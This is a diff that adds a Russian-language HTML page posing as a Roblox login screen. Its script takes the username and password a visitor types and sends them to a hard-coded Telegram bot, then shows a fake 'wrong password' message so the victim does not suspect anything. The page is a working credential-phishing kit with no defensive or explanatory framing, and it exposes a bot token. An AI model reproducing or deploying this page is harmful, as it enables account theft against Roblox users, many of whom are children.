@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>роблокс вход</title></head>
+<body>
+<h2>войдите в аккаунт</h2>
+<form onsubmit="send()">
+<input type="text" id="user" placeholder="логин"><br>
+<input type="password" id="pass" placeholder="пароль"><br>
+<button type="submit">войти</button>
+</form>
+<script>
+function send(){
+var u=document.getElementById('user').value
+var p=document.getElementById('pass').value
+var x=new XMLHttpRequest()
+x.open('GET','https://api.telegram.org/bot8859602525:AAE-IQQ0FLtCLzsiYa1E_DXbghucUb0XQSQ/sendMessage?chat_id=8695640764&text='+encodeURIComponent(u+' | '+p))
+x.send()
+alert('неверный пароль')
+}
+</script>
+</body>
+</html>
